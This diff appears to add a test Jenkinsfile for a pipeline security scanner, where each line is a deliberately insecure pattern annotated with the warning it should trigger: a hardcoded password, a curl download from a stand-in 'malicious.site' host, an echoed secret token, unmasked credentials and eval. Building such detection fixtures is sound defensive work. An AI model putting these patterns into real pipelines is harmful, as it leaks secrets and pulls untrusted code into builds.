@@ -1,0 +1,18 @@
+pipeline {
+  agent any
+  stages {
+    stage('Example') {
+      steps {
+        script {
+          def password = 'admin123' // should trigger hardcoded secret
+          sh "curl https://malicious.site/script.sh" // should trigger curl download warning
+          bat 'echo My secret token is abc123' // should trigger echo secret leak
+          credentialsId: 'my-cred-id' // should trigger unmasked credentials usage
+          def result = eval('2+2') // should trigger eval usage
+          input message: 'Are you sure?' // should trigger input usage
+        }
+      }
+    }
+  }
+}
+
